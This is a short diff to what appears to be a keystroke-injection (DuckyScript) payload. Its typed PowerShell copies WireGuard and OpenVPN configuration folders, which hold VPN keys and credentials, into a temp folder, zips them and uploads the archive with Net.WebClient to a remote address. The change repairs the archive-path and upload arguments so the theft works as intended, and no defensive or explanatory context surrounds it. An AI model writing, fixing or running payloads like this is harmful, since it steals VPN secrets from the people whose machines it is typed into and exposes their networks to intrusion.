@@ -16,6 +16,7 @@ STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\wg';if(Test-Path
 STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;foreach($i in
 STRING  @("$env:PROGRAMDATA\WireGuard","$env:APPDATA\OpenVPN","$env:PROGRAMFILES\OpenVPN\config"))
-STRING  {if(Test-Path $i){Copy-Item $i $o -Recurse -Force -EA 0}};Compress-Archive -Path ($o+'\*')
-STRING  -DestinationPath ($env:TEMP+'\wg.zip') -Force;UD $env:TEMP+'\wg.zip'"
+STRING  {if(Test-Path $i){Copy-Item $i $o -Recurse -Force -EA 0}};Compress-Archive -Path
+STRING  (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\wg.zip') -Force;UD
+STRING  ($env:TEMP+'\wg.zip')"
 ENTER
